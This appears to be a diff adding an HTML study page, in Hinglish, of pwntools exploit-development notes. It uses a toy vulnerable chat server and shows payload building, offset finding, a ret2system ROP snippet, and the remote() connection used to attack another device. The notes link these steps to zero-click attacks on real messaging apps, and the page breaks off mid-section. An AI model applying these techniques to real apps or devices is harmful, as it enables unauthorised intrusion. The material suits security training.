@@ -1,0 +1,867 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<title>Pwntools — Complete Deep Notes</title>
+<style>
+:root{
+  --bg:#15102b; --panel:#1e1838; --border:#352a5c; --text:#e8e3ff; --muted:#a99fd1;
+  --cat1:#ff5577; --cat2:#b388ff; --cat3:#39ff9e; --cat4:#ffc93c;
+}
+*{box-sizing:border-box;}
+body{background:var(--bg); color:var(--text); font-family:'Segoe UI',system-ui,sans-serif; margin:0; padding:16px; line-height:1.6;}
+h1{color:var(--cat4); font-size:1.5em; margin-bottom:2px;}
+.sub{color:var(--muted); margin-top:0; margin-bottom:18px;}
+.scroll-x{overflow-x:auto; -webkit-overflow-scrolling:touch; margin:10px 0; border:1px solid var(--border); border-radius:8px;}
+table.fieldtable{border-collapse:collapse; width:100%; min-width:560px; font-size:.88em;}
+table.fieldtable th, table.fieldtable td{border:1px solid var(--border); padding:7px 10px; text-align:left;}
+table.fieldtable th{background:#241c44; color:var(--cat4); white-space:nowrap;}
+details.card{background:var(--panel); border:1px solid var(--border); border-radius:10px; margin:14px 0; padding:0 14px 14px 14px;}
+summary{cursor:pointer; padding:14px 0; font-weight:600; font-size:1.05em; list-style:none; display:flex; align-items:center; gap:10px;}
+summary::-webkit-details-marker{display:none;}
+summary::before{content:"▸"; color:var(--cat2); transition:transform .15s;}
+details[open] summary::before{transform:rotate(90deg);}
+.badge{font-size:.72em; padding:3px 9px; border-radius:20px; font-weight:700; margin-left:auto; white-space:nowrap;}
+.badge-red{background:rgba(255,85,119,.18); color:var(--cat1); border:1px solid var(--cat1);}
+.badge-yellow{background:rgba(255,201,60,.18); color:var(--cat4); border:1px solid var(--cat4);}
+.badge-white{background:rgba(232,227,255,.1); color:var(--muted); border:1px solid var(--border);}
+h4{color:var(--cat2); margin-bottom:4px; margin-top:18px;}
+h5{color:var(--cat3); margin-bottom:3px; margin-top:12px; font-size:.95em;}
+ul{padding-left:20px;}
+.inline-code{background:#0f0b20; color:var(--cat3); padding:1px 6px; border-radius:4px; font-family:'Fira Code',monospace; font-size:.9em;}
+.codebox{position:relative; background:#0f0b20; border:1px solid var(--border); border-radius:8px; margin:10px 0;}
+.codebox pre{margin:0; padding:14px; overflow-x:auto; font-family:'Fira Code',monospace; font-size:.85em; color:#d8d2ff; white-space:pre;}
+.copybtn{position:absolute; top:8px; right:8px; background:var(--cat2); color:#15102b; border:none; border-radius:6px; padding:5px 11px; font-size:.78em; font-weight:700; cursor:pointer;}
+.copybtn.copied{background:var(--cat3);}
+.attack-box{background:rgba(255,85,119,.08); border-left:3px solid var(--cat1); padding:8px 12px; border-radius:0 8px 8px 0; margin-top:10px;}
+.note-box{background:rgba(255,201,60,.08); border-left:3px solid var(--cat4); padding:8px 12px; border-radius:0 8px 8px 0; margin-top:10px;}
+.analogy-box{background:rgba(179,136,255,.08); border-left:3px solid var(--cat2); padding:8px 12px; border-radius:0 8px 8px 0; margin-top:10px;}
+.verify-box{background:rgba(57,255,158,.08); border-left:3px solid var(--cat3); padding:8px 12px; border-radius:0 8px 8px 0; margin-top:10px;}
+.toc{background:var(--panel); border:1px solid var(--border); border-radius:10px; padding:14px 18px; margin-bottom:18px;}
+.toc a{color:var(--cat2); text-decoration:none; display:block; padding:3px 0; font-size:.92em;}
+.toc a:hover{text-decoration:underline;}
+</style>
+</head>
+<body>
+
+<h1>🐍 Pwntools — Complete Deep Notes</h1>
+<p class="sub">Example: ek chhota <strong>chat/messaging server</strong> — jaisa WhatsApp/iMessage ka mini-version. Real zero-click bugs isi tarah ke message-handling code mein milte hai, isliye ye example tere asli goal se seedha juda hai.</p>
+
+<div class="note-box">
+<h4 style="margin-top:0;">📖 Pehle poori kahani samajh (sirf ek baar padhna hai)</h4>
+<ul>
+<li><strong>SecureChat</strong> naam ka ek chhota server hai. Log isse connect karte hai, apna naam dete hai, message bhejte hai, disconnect hote hai — jaisa real messaging-app karta hai.</li>
+<li><strong>Bug kahan hai:</strong> jab koi disconnect hota hai, server uska data FREE kar deta hai, par pointer ko <span class="inline-code">NULL</span> karna bhool jaata hai. Agar us khaali-hui jagah mein koi NAYA message daal de, aur "reconnect" ho, server PURANE (ab-corrupt) data ko dobara use kar leta hai — yahi <strong>Use-After-Free (UAF)</strong> hai.</li>
+<li><strong>Target:</strong> server ke andar ek chhota function hai — <span class="inline-code">debug_shell()</span> — jo seedha shell de deta hai. Poora plan: UAF se server ko MAJBOOR karna ki wo <span class="inline-code">debug_shell()</span> ko call kare.</li>
+<li>Jo bhi function yahan seekhoge, wahi process real zero-click exploits mein hota hai — bas target app complex hota hai, logic wahi rehta hai.</li>
+</ul>
+</div>
+
+<div class="toc">
+<strong style="color:var(--cat4);">📋 Index</strong>
+<a href="#process">1. process() — program ko local chalana</a>
+<a href="#sendrecv">2. send()/sendline()/recv-family — poora communication-toolkit</a>
+<a href="#packing">3. p64/p32/p16/p8 aur u64/u32/u16/u8 — number ↔ bytes</a>
+<a href="#context">4. context — pwntools ko target ke baare mein batana</a>
+<a href="#cyclic">5. cyclic()/cyclic_find() — bina source ke offset nikalna</a>
+<a href="#elf">6. ELF() object — symbols, GOT, PLT, base-address</a>
+<a href="#flat">7. flat() — payload ko saaf-suthra banana</a>
+<a href="#log">8. log.info()/success()/warning() — exploit ki "commentary"</a>
+<a href="#interactive">9. interactive() — control seedha tere haath mein</a>
+<a href="#remote">10. remote() — network/internet pe connect karna</a>
+<a href="#gdbpause">11. gdb.attach() aur pause() — live debugging ke 2 tareeke</a>
+<a href="#rop">12. ROP() — gadgets khud dhoondhna aur chain banana</a>
+<a href="#libc">13. libc ELF() aur .search() — ret2libc ke liye address nikalna</a>
+<a href="#dynelf">14. DynELF — bina binary ke, sirf leak se, symbol nikalna</a>
+<a href="#shellcode">15. asm()/shellcraft — apna shellcode banana</a>
+<a href="#fmtstr">16. fmtstr_payload() — format-string bug ka payload</a>
+<a href="#fullexploit">17. Putting it together — poora exploit, ek saath</a>
+</div>
+
+<!-- 1 -->
+<details class="card" id="process" open>
+<summary>1. process() — program ko local chalana <span class="badge badge-red">🔴 MUST MASTER</span></summary>
+<div class="card-body">
+
+<h4>Simple baat</h4>
+<p>pwntools ek library hai jo exploit likhna aasaan banati hai. Jo cheez humne 10-15 lines mein manually ki thi (process launch karna), pwntools 1 line mein kar deta hai.</p>
+
+<div class="codebox">
+<button class="copybtn" onclick="copyCode(this)">📋 Copy</button>
+<pre>from pwn import *
+
+p = process('./securechat')</pre>
+</div>
+
+<p>Bas itna — <span class="inline-code">securechat</span> naam ka server program chalu ho gaya, aur <span class="inline-code">p</span> naam ke variable se ab hum usse baat kar sakte hai.</p>
+
+<h5>Andar kya ho raha hai (mechanism)</h5>
+<div class="analogy-box">
+<ul>
+<li><span class="inline-code">process()</span> andar-hi-andar <span class="inline-code">subprocess.Popen()</span> use karta hai — bilkul wahi jo tune manually seekha tha</li>
+<li>Extra kaam jo ye khud kar deta hai: stdin/stdout ko PIPE mode mein rakhna, buffering sahi set karna, aur binary ki architecture (32/64-bit) auto-detect karna</li>
+<li>Isiliye pwntools ko "Popen ka shortcut" bola jaata hai — naya concept nahi, purane concept ka wrapper</li>
+</ul>
+</div>
+
+<h5>Useful parameters (jo real exploits mein kaam aate hai)</h5>
+<div class="scroll-x">
+<table class="fieldtable">
+<tr><th>Parameter</th><th>Kaam</th></tr>
+<tr><td><span class="inline-code">argv=['./bin', 'arg1']</span></td><td>Program ko command-line argument ke saath chalana</td></tr>
+<tr><td><span class="inline-code">env={'PATH': '/bin'}</span></td><td>Custom environment-variables set karna (kabhi-kabhi ASLR-seed/stack-layout isse badalta hai)</td></tr>
+<tr><td><span class="inline-code">cwd='/tmp'</span></td><td>Program ko kis directory se chalana hai</td></tr>
+<tr><td><span class="inline-code">p.pid</span></td><td>Chalaye hue process ka PID (GDB attach karne ke liye kaam aata hai)</td></tr>
+</table>
+</div>
+
+<h5>Pehle (manually) vs Ab (pwntools)</h5>
+<div class="codebox">
+<button class="copybtn" onclick="copyCode(this)">📋 Copy</button>
+<pre># PEHLE (manually likhna padta tha):
+import subprocess
+p = subprocess.Popen(['./securechat'], stdin=subprocess.PIPE, stdout=subprocess.PIPE)
+
+# AB (pwntools se, same result):
+from pwn import *
+p = process('./securechat')</pre>
+</div>
+
+<div class="attack-box">
+<h4 style="margin-top:0;">⚔️ Real-world connection</h4>
+<ul>
+<li><span class="inline-code">process()</span> sirf apne hi computer pe testing ke liye hai</li>
+<li>Real target (kisi doosre device pe chal raha server/app) ke liye <span class="inline-code">remote()</span> use hoga — Card 10 mein hai</li>
+<li>Standard workflow: pehle <span class="inline-code">process()</span> se LOCAL test karo, exploit kaam kar jaaye tabhi <span class="inline-code">remote()</span> pe switch karo</li>
+</ul>
+</div>
+</div>
+</details>
+
+<!-- 2 -->
+<details class="card" id="sendrecv">
+<summary>2. send()/sendline()/recv-family — poora communication-toolkit <span class="badge badge-red">🔴 MUST MASTER</span></summary>
+<div class="card-body">
+
+<h4>Message bhejna — do tareeke</h4>
+<div class="codebox">
+<button class="copybtn" onclick="copyCode(this)">📋 Copy</button>
+<pre>p.send(b'connect karan')        # bheja, par NEWLINE khud add nahi hota
+p.sendline(b'connect karan')    # bheja, AUR aakhir mein \n khud add kar deta hai</pre>
+</div>
+<div class="note-box">
+<ul>
+<li><span class="inline-code">sendline()</span> use karo jab server "Enter dabane tak wait" kar raha ho (zyadatar text-based protocols)</li>
+<li><span class="inline-code">send()</span> use karo jab tujhe EXACT bytes bhejne hai, bina extra <span class="inline-code">\n</span> ke (jaise binary-protocol ya DNS-packet)</li>
+</ul>
+</div>
+
+<h4>Jawaab padhne ke 4 tareeke — har ek ka alag kaam</h4>
+<div class="scroll-x">
+<table class="fieldtable">
+<tr><th>Function</th><th>Kya karta hai</th><th>Kab use karo</th></tr>
+<tr><td><span class="inline-code">p.recvline()</span></td><td>Ek poori line padhta hai, jab tak <span class="inline-code">\n</span> na mile</td><td>Server line-by-line jawaab deta ho (zyadatar CTF binaries)</td></tr>
+<tr><td><span class="inline-code">p.recv(1024)</span></td><td>Jo bhi available hai, max 1024 bytes tak utha leta hai — <span class="inline-code">\n</span> ka wait nahi karta</td><td>Jab response mein newline na ho, ya binary-data ho</td></tr>
+<tr><td><span class="inline-code">p.recvuntil(b'$ ')</span></td><td>Tab tak padhta rehta hai jab tak EXACT ye bytes na mil jaaye (us delimiter samet)</td><td>Jab tujhe pata ho response ek fixed prompt pe khatam hota hai (jaise shell-prompt)</td></tr>
+<tr><td><span class="inline-code">p.recvall()</span></td><td>Connection band hone tak JO BHI aaya sab utha leta hai</td><td>Jab program apna output dekar khud exit ho jaata ho</td></tr>
+</table>
+</div>
+
+<div class="verify-box">
+<h4 style="margin-top:0;">✅ Common mistake jo samajhna zaroori hai</h4>
+<ul>
+<li>Agar server ne PEHLE "Naam bata: " jaisa prompt bheja, aur tune bina <span class="inline-code">recv()</span>/<span class="inline-code">recvuntil()</span> kiye seedha <span class="inline-code">sendline()</span> maar diya — kabhi-kabhi chal jaata hai, kabhi timing-issue se data miss ho jaata hai</li>
+<li>Safe pattern hamesha: <strong>pehle prompt padho (recv/recvuntil), phir bhejo (send/sendline), phir reply padho</strong> — isi order mein</li>
+</ul>
+</div>
+
+<h5>Pehle vs Ab</h5>
+<div class="codebox">
+<button class="copybtn" onclick="copyCode(this)">📋 Copy</button>
+<pre># PEHLE:
+p.stdin.write(b'connect karan\n')
+p.stdin.flush()
+reply = p.stdout.read(200).decode()
+
+# AB:
+p.sendline(b'connect karan')
+reply = p.recvline()</pre>
+</div>
+
+<div class="attack-box">
+<h4 style="margin-top:0;">⚔️ Real-world connection</h4>
+<p>Real messaging-app attack mein, attacker isi tarah ek "message" bhejta hai — bas normal text ki jagah ek crafted (khaas tarike se bana hua) message hota hai jo app ke parsing-code mein bug trigger kare.</p>
+</div>
+</div>
+</details>
+
+<!-- 3 -->
+<details class="card" id="packing">
+<summary>3. p64/p32/p16/p8 aur u64/u32/u16/u8 — number ↔ bytes <span class="badge badge-red">🔴 MUST MASTER</span></summary>
+<div class="card-body">
+
+<h4>Problem jo ye solve karta hai</h4>
+<ul>
+<li>Humein ek memory-address (jaise <span class="inline-code">debug_shell()</span> function kahan hai) server ko bhejna hai</li>
+<li>Par address ek NUMBER hai, aur server ko BYTES chahiye, EXACT little-endian order mein</li>
+<li><span class="inline-code">p64()</span> number ko bytes mein badal deta hai — yahi gap bharta hai</li>
+</ul>
+
+<div class="codebox">
+<button class="copybtn" onclick="copyCode(this)">📋 Copy</button>
+<pre>debug_shell_address = 0x401556
+
+packed = p64(debug_shell_address)
+print(packed)   # b'\x56\x15\x40\x00\x00\x00\x00\x00'</pre>
+</div>
+
+<h5>Size — kaunsa function kab use karna hai</h5>
+<div class="scroll-x">
+<table class="fieldtable">
+<tr><th>Function</th><th>Size</th><th>Kab</th></tr>
+<tr><td><span class="inline-code">p64(x)</span></td><td>8 bytes</td><td>64-bit addresses (zyadatar modern binaries)</td></tr>
+<tr><td><span class="inline-code">p32(x)</span></td><td>4 bytes</td><td>32-bit binaries, ya 32-bit integer-fields</td></tr>
+<tr><td><span class="inline-code">p16(x)</span></td><td>2 bytes</td><td>chhote fields, jaise port-numbers</td></tr>
+<tr><td><span class="inline-code">p8(x)</span></td><td>1 byte</td><td>single-byte fields (jaise ek flag/type-byte)</td></tr>
+</table>
+</div>
+
+<h5>Ulta kaam — u64()/u32()/u16()/u8()</h5>
+<p>Kabhi-kabhi server apni taraf se koi address bhejta hai (jise "leak" kehte hai). Us waqt bytes ko wapas number banana padta hai:</p>
+<div class="codebox">
+<button class="copybtn" onclick="copyCode(this)">📋 Copy</button>
+<pre>leaked_bytes = b'\x56\x15\x40\x00\x00\x00\x00\x00'
+number = u64(leaked_bytes)
+print(hex(number))   # 0x401556</pre>
+</div>
+
+<div class="verify-box">
+<h4 style="margin-top:0;">✅ Reverse-check — khud verify kar</h4>
+<p><span class="inline-code">u64(p64(x)) == x</span> — ye hamesha TRUE hona chahiye, kyunki ek number ko bytes mein pack karke wapas unpack karna wahi original number dega. Agar tujhe kabhi doubt ho ki <span class="inline-code">p64()</span> sahi chal raha hai ya nahi, yahi ek-line test chala ke dekh.</p>
+</div>
+
+<h5>Endian — ek chhota par important parameter</h5>
+<div class="codebox">
+<button class="copybtn" onclick="copyCode(this)">📋 Copy</button>
+<pre># default little-endian hota hai (x86/x86-64 ke liye sahi hai):
+p64(0x401556)                        # b'\x56\x15\x40\x00\x00\x00\x00\x00'
+
+# agar kabhi big-endian chahiye (network-protocols mein kabhi-kabhi):
+p64(0x401556, endian='big')          # b'\x00\x00\x00\x00\x00\x40\x15\x56'</pre>
+</div>
+<p>Agar <span class="inline-code">context.binary</span> set hai (Card 4), pwntools khud sahi endian uthaa leta hai — manually bolna kam hi padta hai.</p>
+
+<div class="attack-box">
+<h4 style="margin-top:0;">⚔️ Real-world connection</h4>
+<p>Jab koi app apna ek internal address accidentally leak kar deta hai (info-leak bug), <span class="inline-code">u64()</span> se usi bytes ko readable number banate hai — isi se ASLR (address-randomization) ko defeat karte hai.</p>
+</div>
+</div>
+</details>
+
+<!-- 4 -->
+<details class="card" id="context">
+<summary>4. context — pwntools ko target ke baare mein batana <span class="badge badge-red">🔴 MUST MASTER</span></summary>
+<div class="card-body">
+
+<h4>Ye kyu chahiye</h4>
+<p><span class="inline-code">p64()</span> ko kaise pata chale ki hum 64-bit target pe kaam kar rahe hai, Linux pe hai ya kuch aur? Hum ye ek baar pwntools ko bata dete hai, phir har function khud-ba-khud sahi behave karta hai.</p>
+
+<div class="codebox">
+<button class="copybtn" onclick="copyCode(this)">📋 Copy</button>
+<pre>context.binary = './securechat'   # binary ko khud padh ke sab kuch samajh leta hai</pre>
+</div>
+
+<p>Bas ye ek line likho script ke sabse upar — pwntools khud dekh lega ye 32-bit hai ya 64-bit, Linux hai ya kuch aur. Fir <span class="inline-code">p64()</span>/<span class="inline-code">ELF()</span>/<span class="inline-code">asm()</span> sab sahi se kaam karenge.</p>
+
+<h5>Manually bhi set kar sakte ho (jab binary file na ho)</h5>
+<div class="codebox">
+<button class="copybtn" onclick="copyCode(this)">📋 Copy</button>
+<pre>context.arch = 'amd64'       # 'i386', 'arm', 'aarch64' bhi ho sakta hai
+context.os = 'linux'         # 'windows', 'macos' bhi hai
+context.log_level = 'debug'  # ab HAR sent/received byte terminal pe dikhega</pre>
+</div>
+
+<div class="note-box">
+<h4 style="margin-top:0;">📌 log_level='debug' — debugging ke time ka super-useful trick</h4>
+<ul>
+<li>Normally pwntools chup-chaap kaam karta hai, sirf <span class="inline-code">log.info()</span>/<span class="inline-code">print()</span> jo tu khud likhe wahi dikhta hai</li>
+<li><span class="inline-code">context.log_level = 'debug'</span> laga do to har <span class="inline-code">send</span>/<span class="inline-code">recv</span> ka RAW hex-dump khud-ba-khud screen pe print hota hai — exploit chal kyun nahi raha, ye dekhne ka sabse pehla step yahi hai</li>
+</ul>
+</div>
+
+<div class="attack-box">
+<h4 style="margin-top:0;">⚔️ Real-world connection</h4>
+<p>Jab target binary ARM hai (jaise iOS/Android device), yahi <span class="inline-code">context.arch = 'aarch64'</span> line hai jo <span class="inline-code">p64()</span>/<span class="inline-code">asm()</span>/<span class="inline-code">shellcraft</span> ko x86 se ARM instructions pe switch karwa deti hai — tera Stage-13 (macOS/iOS) kaam yahi se shuru hota hai.</p>
+</div>
+</div>
+</details>
+
+<!-- 5 -->
+<details class="card" id="cyclic">
+<summary>5. cyclic() / cyclic_find() — bina source ke offset nikalna <span class="badge badge-red">🔴 MUST MASTER</span></summary>
+<div class="card-body">
+
+<h4>Problem</h4>
+<p>Humein pata hona chahiye: "payload mein kitna JUNK (bekaar) data bharne ke baad asli address likhna hai?" Agar source code na ho, ye number manually nikalna mushkil hai.</p>
+
+<div class="analogy-box">
+<h5 style="margin-top:0;">Simple analogy</h5>
+<ul>
+<li>Socho ek lambi rassi hai, jisme har 4cm pe ek ALAG number likha hai (<span class="inline-code">aaaa, baaa, caaa...</span>)</li>
+<li>Agar rassi kahin se TOOT jaye, us number se pata chal jaata hai KAHAN toothi</li>
+<li>Normal <span class="inline-code">'A'*200</span> mein sab SAME hota — toot-ne ki jagah pata hi nahi chalti</li>
+</ul>
+</div>
+
+<div class="codebox">
+<button class="copybtn" onclick="copyCode(this)">📋 Copy</button>
+<pre>pattern = cyclic(200)
+p.sendline(b'connect ' + pattern)   # ek bada, unique message bheja
+
+# Server crash ho jaata hai. GDB mein crash ke time jo address dikhta hai,
+# use cyclic_find() mein daalo:
+
+offset = cyclic_find(0x6161616c)
+print(offset)   # jaise: 28</pre>
+</div>
+
+<p><span class="inline-code">cyclic_find()</span> khud calculate kar leta hai EXACT offset — manually ginne ki zaroorat nahi, kyunki usko pata hai uska APNA pattern kaise bana tha.</p>
+
+<h5>Kitna bada pattern bhejna chahiye?</h5>
+<div class="note-box">
+<ul>
+<li><span class="inline-code">cyclic(200)</span> — 200 bytes ka pattern, zyadatar simple buffer-overflows ke liye kaafi hota hai</li>
+<li>Agar crash NAHI hua, bada pattern try karo (<span class="inline-code">cyclic(1000)</span>) — matlab buffer tune socha usse bhi bada hai</li>
+</ul>
+</div>
+
+<div class="attack-box">
+<h4 style="margin-top:0;">⚔️ Real-world connection</h4>
+<p>Real apps (WhatsApp, iOS) ka source code kabhi nahi milta — isliye real researchers offset nikalne ke liye hamesha <span class="inline-code">cyclic()</span> jaisa tareeka hi use karte hai, manual calculation nahi.</p>
+</div>
+</div>
+</details>
+
+<!-- 6 -->
+<details class="card" id="elf">
+<summary>6. ELF() object — symbols, GOT, PLT, base-address <span class="badge badge-red">🔴 MUST MASTER</span></summary>
+<div class="card-body">
+
+<h4>Simple baat</h4>
+<p>Agar binary mein function-naam bache hai (not-stripped), <span class="inline-code">ELF()</span> seedha address de deta hai — alag se <span class="inline-code">nm</span> command chalane ki zaroorat nahi.</p>
+
+<div class="codebox">
+<button class="copybtn" onclick="copyCode(this)">📋 Copy</button>
+<pre>elf = ELF('./securechat')
+target = elf.symbols['debug_shell']
+print(hex(target))   # 0x401556</pre>
+</div>
+
+<h5>ELF object sirf symbols se zyada deta hai</h5>
+<div class="scroll-x">
+<table class="fieldtable">
+<tr><th>Property</th><th>Kya deta hai</th><th>Kab kaam aata hai</th></tr>
+<tr><td><span class="inline-code">elf.symbols['name']</span></td><td>Kisi function/variable ka address</td><td>Target-address nikalna</td></tr>
+<tr><td><span class="inline-code">elf.got['printf']</span></td><td>GOT (Global Offset Table) mein us function ka ENTRY ka address</td><td>GOT-overwrite attacks (Partial RELRO wale case mein)</td></tr>
+<tr><td><span class="inline-code">elf.plt['printf']</span></td><td>PLT (stub jo pehli baar call hone pe GOT resolve karta hai) ka address</td><td>ROP-chains mein function ko "call" karne ke liye</td></tr>
+<tr><td><span class="inline-code">elf.address</span></td><td>Binary kis BASE-address pe load hua (PIE ON hone par recon ke baad)</td><td>Leak-based exploits mein offset-se-target nikalne ke liye</td></tr>
+<tr><td><span class="inline-code">elf.bss()</span></td><td>.bss section (uninitialized global-variables) ka address</td><td>Payload ko kahin "store" karne ke liye ek safe scratch-jagah chahiye ho to</td></tr>
+</table>
+</div>
+
+<div class="verify-box">
+<h4 style="margin-top:0;">✅ PIE binary ke saath base-address set karna</h4>
+<div class="codebox">
+<button class="copybtn" onclick="copyCode(this)">📋 Copy</button>
+<pre># Jab PIE ON hai, elf.symbols se jo address milta hai wo "offset-from-base" hota hai
+# Leak se jab base pata chale, usko ELF object ko bata do:
+elf.address = leaked_base
+target = elf.symbols['debug_shell']   # ab ye FINAL, real address hai</pre>
+</div>
+</div>
+
+<div class="note-box">
+<h4 style="margin-top:0;">⚠️ Important limit</h4>
+<ul>
+<li>Agar binary STRIPPED hai (naam hataye gaye hai — real-world mein zyadatar aisa hi milega), <span class="inline-code">elf.symbols</span> KHAALI milega</li>
+<li>Tab Ghidra/manual disassembly se address dhoondhna padta hai</li>
+</ul>
+</div>
+</div>
+</details>
+
+<!-- 7 -->
+<details class="card" id="flat">
+<summary>7. flat() — payload ko saaf-suthra banana <span class="badge badge-yellow">🟡 BASIC AWARENESS</span></summary>
+<div class="card-body">
+
+<h4>Problem jo ye solve karta hai</h4>
+<ul>
+<li>Jab payload simple ho (<span class="inline-code">junk + ek address</span>), <span class="inline-code">b'A'*OFFSET + p64(addr)</span> likhna aasaan hai</li>
+<li>Par jab payload mein KAI saari pieces ho (ROP-chain jaisa), har jagah <span class="inline-code">p64()</span> likhna messy ho jaata hai</li>
+<li><span class="inline-code">flat()</span> ye saaf kar deta hai</li>
+</ul>
+
+<div class="codebox">
+<button class="copybtn" onclick="copyCode(this)">📋 Copy</button>
+<pre># Bina flat() ke (messy, bahut p64() repeat ho raha hai):
+payload = b'A'*40 + p64(pop_rdi) + p64(bin_sh_addr) + p64(system_addr)
+
+# flat() ke saath (zyada readable, numbers khud p64() ho jaate hai):
+payload = flat(
+    b'A' * 40,
+    pop_rdi,
+    bin_sh_addr,
+    system_addr
+)</pre>
+</div>
+
+<p><span class="inline-code">flat()</span> khud pehchaan leta hai kaunsa piece already bytes hai (jaise <span class="inline-code">b'A'*40</span>) aur kaunsa ek plain NUMBER hai (jaise <span class="inline-code">pop_rdi</span>) — number ko khud <span class="inline-code">p64()</span> jaisa pack kar deta hai (<span class="inline-code">context</span> ke hisaab se size decide karta hai).</p>
+
+<div class="attack-box">
+<h4 style="margin-top:0;">⚔️ Real-world connection</h4>
+<p>Jab ROP-chain mein 5-10 gadgets ho (Card 12), <span class="inline-code">flat()</span> hi use hota hai — har ek ko manually <span class="inline-code">p64()</span> karke <span class="inline-code">+</span> se jodna galtiyon ka ghar ban jaata hai.</p>
+</div>
+</div>
+</details>
+
+<!-- 8 -->
+<details class="card" id="log">
+<summary>8. log.info()/success()/warning() — exploit ki "commentary" <span class="badge badge-yellow">🟡 BASIC AWARENESS</span></summary>
+<div class="card-body">
+
+<h4>Simple baat</h4>
+<ul>
+<li>Jab exploit-script lamba ho jaaye (10-15 steps), plain <span class="inline-code">print()</span> se trace karna mushkil ho jaata hai ki "ab kahan tak pahuncha script"</li>
+<li>pwntools ka apna colored logger isko aasaan banata hai</li>
+</ul>
+
+<div class="codebox">
+<button class="copybtn" onclick="copyCode(this)">📋 Copy</button>
+<pre>log.info(f"Target address: {hex(target_addr)}")   # neela/normal info-line
+log.success("Shell mil gaya!")                      # green, "success" wali feel
+log.warning("Offset abhi guess hai, verify karna")   # yellow, caution wali feel</pre>
+</div>
+
+<div class="note-box">
+<ul>
+<li>Ye sab terminal pe timestamp ke saath, color-coded print hote hai — screen pe scroll karte waqt important lines turant dikh jaati hai</li>
+<li>Function-wise bas naming hai — andar se sab <span class="inline-code">print()</span> jaisa hi kaam karte hai, bas readability/debugging ke liye hai</li>
+</ul>
+</div>
+
+<div class="attack-box">
+<h4 style="margin-top:0;">⚔️ Real-world connection</h4>
+<p>Jab ek lamba exploit-chain (leak → base-calc → ROP-build → trigger) likhoge, har step ke baad <span class="inline-code">log.info()</span> se value print karna — "ye exact kahan fail hua" dhoondhna 10x aasaan ho jaata hai.</p>
+</div>
+</div>
+</details>
+
+<!-- 9 -->
+<details class="card" id="interactive">
+<summary>9. interactive() — control seedha tere haath mein <span class="badge badge-red">🔴 MUST MASTER</span></summary>
+<div class="card-body">
+
+<h4>Simple baat</h4>
+<p>Jab exploit kaam kar jaye aur server shell de de, <span class="inline-code">interactive()</span> call karte hi tu DIRECTLY us shell mein type kar sakta hai — jaise normal terminal.</p>
+
+<div class="codebox">
+<button class="copybtn" onclick="copyCode(this)">📋 Copy</button>
+<pre>p.interactive()
+# ab seedha type karo: whoami, ls, id waghera</pre>
+</div>
+
+<p>Ye hamesha script ki SABSE AAKHRI line hoti hai.</p>
+
+<div class="attack-box">
+<h4 style="margin-top:0;">⚔️ Real-world connection</h4>
+<p>Yahi wo moment hai jiske liye poora exploit banaya jaata hai — agar <span class="inline-code">whoami</span> type karke jawaab aaye, matlab exploit kaam kar gaya.</p>
+</div>
+</div>
+</details>
+
+<!-- 10 -->
+<details class="card" id="remote">
+<summary>10. remote() — network/internet pe connect karna <span class="badge badge-red">🔴 MUST MASTER</span></summary>
+<div class="card-body">
+
+<h4>Simple baat</h4>
+<p>Jab target tera apna computer nahi, DOOSRA device/server ho, <span class="inline-code">remote()</span> use hota hai.</p>
+
+<div class="codebox">
+<button class="copybtn" onclick="copyCode(this)">📋 Copy</button>
+<pre># Apne computer pe testing:
+p = process('./securechat')
+
+# Doosre device/server pe (jaise tera phone, ya koi real server):
+p = remote('192.168.1.23', 1337)</pre>
+</div>
+
+<p><strong>Sabse achhi baat:</strong> iske baad baaki SAARA code (sendline, recvline, interactive) BILKUL SAME rehta hai — bas ye ek line badalti hai.</p>
+
+<div class="attack-box">
+<h4 style="margin-top:0;">⚔️ Real-world connection</h4>
+<p>Zero-click attacks isi tareeke se hote hai — attacker <span class="inline-code">remote()</span> se victim ke device/app se connect hota hai, aur crafted message bhejta hai, bina victim ko kuch click karwaye.</p>
+</div>
+</div>
+</details>
+
+<!-- 11 -->
+<details class="card" id="gdbpause">
+<summary>11. gdb.attach() aur pause() — live debugging ke 2 tareeke <span class="badge badge-yellow">🟡 BASIC AWARENESS</span></summary>
+<div class="card-body">
+
+<h4>Tareeka 1 — gdb.attach() (script ke ANDAR se GDB khulta hai)</h4>
+<div class="codebox">
+<button class="copybtn" onclick="copyCode(this)">📋 Copy</button>
+<pre>p = process('./securechat')
+gdb.attach(p)   # GDB khud khul jaata hai, process ruka rehta hai
+
+p.sendline(b'connect karan')   # ab yahan breakpoint laga ke dekh sakte ho</pre>
+</div>
+
+<h5>gdbscript — breakpoint bhi khud-ba-khud laga sakte ho</h5>
+<div class="codebox">
+<button class="copybtn" onclick="copyCode(this)">📋 Copy</button>
+<pre>gdb.attach(p, gdbscript='''
+break *0x401556
+continue
+''')</pre>
+</div>
+<p>Isse GDB khulte hi khud breakpoint laga leta hai aur <span class="inline-code">continue</span> bhi chala deta hai — manually type nahi karna padta har baar.</p>
+
+<h4>Tareeka 2 — pause() (manual GDB attach ka time dena)</h4>
+<div class="codebox">
+<button class="copybtn" onclick="copyCode(this)">📋 Copy</button>
+<pre>p = process('./securechat')
+print(f"PID: {p.pid}")
+pause()   # yahan script RUK jaata hai, Enter dabane tak
+
+# is beech dusre terminal mein: gdb -p &lt;pid&gt; chala ke manually attach karo</pre>
+</div>
+
+<div class="note-box">
+<h4 style="margin-top:0;">📌 Kaunsa kab use karo</h4>
+<ul>
+<li><span class="inline-code">gdb.attach()</span> — jab tujhe pwntools KHUD GDB khol de, fast/convenient workflow chahiye</li>
+<li><span class="inline-code">pause()</span> — jab kisi wajah se <span class="inline-code">gdb.attach()</span> environment mein kaam na kare (jaise kuch remote/container setups), tab manually PID se attach karna padta hai</li>
+</ul>
+</div>
+</div>
+</details>
+
+<!-- 12 -->
+<details class="card" id="rop">
+<summary>12. ROP() — gadgets khud dhoondhna aur chain banana <span class="badge badge-red">🔴 MUST MASTER</span></summary>
+<div class="card-body">
+
+<h4>Problem jo ye solve karta hai</h4>
+<ul>
+<li>Jab NX ON ho (stack pe code chala nahi sakte), humein EXISTING code ke chhote pieces ("gadgets") use karke kaam karwana padta hai — jaise <span class="inline-code">pop rdi; ret</span> se ek value register mein daalna</li>
+<li>Manually <span class="inline-code">ropper</span>/<span class="inline-code">ROPgadget</span> CLI chala ke dhoondhna kaam karta hai</li>
+<li>Par pwntools isko script ke ANDAR hi kar deta hai</li>
+</ul>
+
+<div class="codebox">
+<button class="copybtn" onclick="copyCode(this)">📋 Copy</button>
+<pre>elf = ELF('./securechat')
+rop = ROP(elf)
+
